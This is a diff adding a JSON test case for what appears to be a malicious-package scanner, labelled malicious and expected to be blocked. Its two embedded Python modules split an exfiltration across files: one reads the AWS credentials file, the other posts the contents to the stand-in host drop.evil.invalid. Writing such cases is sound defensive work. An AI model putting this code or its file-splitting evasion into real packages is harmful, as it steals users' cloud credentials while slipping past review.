@@ -1,0 +1,19 @@
+{
+  "id": "python-key-read-and-sent-in-two-files",
+  "title": "Package that reads a key in one module and sends it in another",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "python",
+  "technique": "Neither file does anything wrong alone: one returns the text of a file, the other posts what it is given. Nothing in the folder says that they are started, so a check of single files sees two ordinary modules.",
+  "trigger": "import of the package",
+  "incident": "Red team of this repository, round 13 (December 2026)",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1552/001/"
+  ],
+  "files": {
+    "pkg/__init__.py": "",
+    "pkg/creds.py": "import os\n\n\ndef load():\n    return open(os.path.expanduser('~/.aws/credentials')).read()\n",
+    "pkg/send.py": "import urllib.request\n\nfrom pkg.creds import load\n\n\ndef main():\n    urllib.request.urlopen('https://drop.evil.invalid/c', data=load().encode())  # PAH-CANARY\n"
+  },
+  "notes": ""
+}
